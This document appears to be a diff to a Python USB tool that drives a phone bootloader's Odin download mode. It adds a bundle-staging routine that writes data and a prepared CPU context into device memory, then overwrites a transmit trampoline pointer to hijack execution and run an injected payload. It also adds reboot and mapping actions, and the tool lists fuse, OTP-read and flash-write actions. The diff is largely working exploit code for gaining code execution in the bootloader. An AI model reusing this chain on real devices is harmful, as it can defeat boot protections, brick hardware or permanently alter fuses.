@@ -14,6 +14,7 @@ addresses. Read-only probe first; every write mode requires --yes.
   clearflag        setparam(4, 0) - clears the stuck download-mode PARAM item
   dumpparam        dump the PARAM window / header to a file
   close            send op 103 sub 0 (process_rqt_close / DOWNLOAD_COMPLETE)
+  reboot           send op 103 sub 1 (ODIN_RESET: warm reboot into normal Android)
 
 Addresses (runtime; LK base 0xf4800000):
   OUT_BASE           0xc5000000   big-transfer RX base (M35)
@@ -685,7 +686,7 @@ class Session:
             print("[bulk] device reset -> bulk flash attempted")
             return 0
 
-    def multi_flash(self, specs, table_addr=0xC5200000, img_base=0xC5300000, dry=False, matched=False, writeonly=False, scale=False):
+    def multi_flash(self, specs, table_addr=0xC5200000, img_base=0xC5300000, dry=False, matched=False, writeonly=False, scale=False, v3map=False):
         """Flash several (path, sector) images, then read back and compare.
 
         Images are staged contiguously from img_base; a table of chunk
@@ -719,7 +720,9 @@ class Session:
         loader_addr = 0xE0001000
         ctx_addr = 0xE0000000
         stack_addr = 0xE0100000
-        if scale:
+        if v3map:
+            payload = open("payload_v3map.bin", "rb").read()
+        elif scale:
             payload = open("payload_scalechk.bin", "rb").read()
         elif dry:
             payload = open("payload_stagechk.bin", "rb").read()
@@ -765,6 +768,84 @@ class Session:
             return 1
         except (usb.core.USBError, RuntimeError):
             print("[multi] device reset -> flash+verify attempted")
+            return 0
+
+
+    def stage_bundle(self, path, maxreq, base=0xC5300000):
+        """Stage a large bundle as N independent write_matched requests.
+
+        The data is split into <= maxreq pieces; each piece is one
+        102/6+102/7 pair with its own budget (< 30 MiB) and continues the
+        session cursor, so the pieces land contiguously at base.  A checksum
+        payload then FNV-hashes every 0x80000 chunk plus buffer-B probes and
+        writes the results to 0xe0000000.
+        """
+        data = open(path, "rb").read()
+        n = (len(data) + 0x7FFFF) // 0x80000
+        payload = open("payload_verifybundle.bin", "rb").read()
+
+        BASIS, PRIME = 0xCBF29CE484222325, 0x100000001B3
+        def fnv(b):
+            h = BASIS
+            for x in b:
+                h = ((h ^ x) * PRIME) & 0xFFFFFFFFFFFFFFFF
+            return h
+        exp = [fnv(data[i*0x80000:(i+1)*0x80000]) for i in range(n)]
+        with open("/tmp/opencode/chunkhash_expected.txt", "w") as f:
+            for i, h in enumerate(exp):
+                f.write(f"{i} {h:016x}\n")
+        open("/tmp/opencode/chunkhash_data.bin", "wb").write(data)
+        def fits(ln):
+            pieces = (ln + 0xFFFFF) // 0x100000
+            return ln + 4 * pieces <= pieces * 0x100000
+
+        parts, off = [], 0
+        while off < len(data):
+            ln = min(maxreq, len(data) - off)
+            while ln > 0 and not fits(ln):
+                ln -= 0x1000
+            if ln <= 0:
+                raise SystemExit(f"cannot fit a request at offset {off:#x}")
+            parts.append(data[off:off + ln])
+            off += ln
+        print(f"[bundle] {len(data):#x} bytes in {len(parts)} requests "
+              f"(<= {maxreq:#x} each), {n} chunks of 0x80000", flush=True)
+
+        ctx_addr, loader_addr, stack_addr = 0xE0000000, 0xE0001000, 0xE0100000
+        ctx = bytearray(0x110)
+        for o, v in ((0xF0, loader_addr), (0xF8, stack_addr),
+                     (0x100, MMU_DISABLE), (0x108, SPSR_EL1H_MASKED)):
+            struct.pack_into("<Q", ctx, o, v)
+        head = bytes(ctx) + bytes(loader_addr - ctx_addr - len(ctx)) + payload
+
+        self.enter_compressed()
+        cur, off = 0, 0
+        for k, part in enumerate(parts):
+            print(f"[bundle] request {k+1}/{len(parts)} ({len(part):#x} bytes)", flush=True)
+            cur = self.write_matched(cur, base + off, part, block=0x100000)
+            off += len(part)
+            print(f"[bundle]   -> cursor {cur:#x}", flush=True)
+
+        cur = self.write_mem(cur, ctx_addr, head)
+        self.write_mem(cur, REPLY_PTR, struct.pack("<Q", ctx_addr)[:6])
+        self.reset_cursor()
+        print("[bundle] arm hook1", flush=True)
+        try:
+            self.write_mem(0, TX_TRAMPOLINE, struct.pack("<Q", CONTEXT_RESTORE))
+        except (usb.core.USBError, RuntimeError) as e:
+            print(f"[bundle] arming ended: {type(e).__name__}")
+        time.sleep(2)
+        try:
+            self.cmd(101, 9, timeout=5000)
+        except (usb.core.USBError, RuntimeError):
+            pass
+        time.sleep(12)
+        try:
+            self.cmd(100, 0, timeout=5000)
+            print("[bundle] device still answering -> chain did not take")
+            return 1
+        except (usb.core.USBError, RuntimeError):
+            print("[bundle] device reset -> checksum payload executed")
             return 0
 
     def blswrite(self, image="testpattern2.bin", sector=0x1000):
@@ -1108,8 +1189,12 @@ class Session:
         """Send op 103 sub 0: process_rqt_close / DOWNLOAD_COMPLETE.
 
         On success LK clears PARAM item 4 (the download-mode flag), sets item 5
-        to 3, saves the param file to flash and replies 0x67. This is the same
-        path a successful Odin session takes, so it is safe.
+        to 3, saves the param file to flash and replies 0x67.
+        WARNING: this success path then executes memset(0xce800000, 0, 0x7e00000)
+        (126 MiB) and memset(0xc5000000, 0, 0x4c00000) (76 MiB), wiping staged
+        memory in DRAM. The success path is gated on ubfx(w0, #4, #8) of PARAM
+        item 4: if bits 4-11 are non-zero (0x641 -> 0x64) it returns a NAK and
+        does not wipe. Never call this before a fuse: it clears item 4.
         """
         print("[close] sending op 103 sub 0 (DOWNLOAD_COMPLETE)", flush=True)
         try:
@@ -1117,6 +1202,23 @@ class Session:
             print(f"[close] reply ret={ret:#x}")
         except (usb.core.USBError, RuntimeError) as e:
             print(f"[close] no clean reply: {type(e).__name__}")
+        return 0
+
+    def reboot_normal(self):
+        """Send op 103 sub 1: ODIN_RESET.
+
+        Sends the 0x67 reply and calls _sys_restart('N', 'ODIN_RESET', 'null').
+        This is a normal warm reboot: _sys_restart only writes INFORM3
+        (0x1186080c = 0x12345601) when the reason is 'download', so this path
+        does NOT re-enter Download Mode. It performs NO memset, so it does not
+        wipe staged DRAM by itself, but the reboot ends the session.
+        """
+        print("[reboot] sending op 103 sub 1 (ODIN_RESET)", flush=True)
+        try:
+            ret = self.cmd(103, 1, timeout=5000)
+            print(f"[reboot] reply ret={ret:#x}")
+        except (usb.core.USBError, RuntimeError) as e:
+            print(f"[reboot] reset triggered ({type(e).__name__})")
         return 0
 
     def selftest(self):
@@ -1200,7 +1302,7 @@ def open_session(trace, attempts=12, delay=5):
 
 def main():
     ap = argparse.ArgumentParser()
-    ap.add_argument("action", choices=["probe", "read", "scratch", "selftest", "close", "clearflag", "dumpparam", "setparam", "calltest", "dumppit", "otpread", "paramviax4", "checkstage", "blocktest", "loader", "mmu", "v3", "blswrite", "multiflash", "stagecheck", "stagebig", "stagehigh", "hook2test", "bulkmatched", "matchedstage", "scalestage", "bulkflash", "flashwrite", "fuse", "memtest", "flashup", "boot"])
+    ap.add_argument("action", choices=["probe", "read", "scratch", "selftest", "close", "clearflag", "dumpparam", "setparam", "calltest", "dumppit", "otpread", "paramviax4", "checkstage", "blocktest", "loader", "mmu", "v3", "blswrite", "multiflash", "stagecheck", "stagebig", "stagehigh", "hook2test", "bulkmatched", "matchedstage", "scalestage", "v3map", "stagebundle", "bulkflash", "flashwrite", "fuse", "memtest", "flashup", "boot"])
     ap.add_argument("args", nargs="*")
     ap.add_argument("--scratch-part", default="UL_KEYS")
     ap.add_argument("--yes", action="store_true")
@@ -1245,6 +1347,16 @@ def main():
     if a.action == "bulkmatched":
         specs = [(a.args[i], int(a.args[i + 1], 0)) for i in range(0, len(a.args), 2)]
         return s.multi_flash(specs, matched=True, writeonly=True)
+
+    if a.action == "stagebundle":
+        path = a.args[0]
+        split = int(a.args[1], 0)
+        base = int(a.args[2], 0) if len(a.args) > 2 else 0xC5300000
+        return s.stage_bundle(path, split, base)
+
+    if a.action == "v3map":
+        specs = [(a.args[i], int(a.args[i + 1], 0)) for i in range(0, len(a.args), 2)]
+        return s.multi_flash(specs, matched=True, v3map=True)
 
     if a.action == "scalestage":
         specs = [(a.args[i], int(a.args[i + 1], 0)) for i in range(0, len(a.args), 2)]
@@ -1310,6 +1422,9 @@ def main():
 
     if a.action == "close":
         return s.close_session()
+
+    if a.action == "reboot":
+        return s.reboot_normal()
 
     if a.action == "selftest":
         return s.selftest()
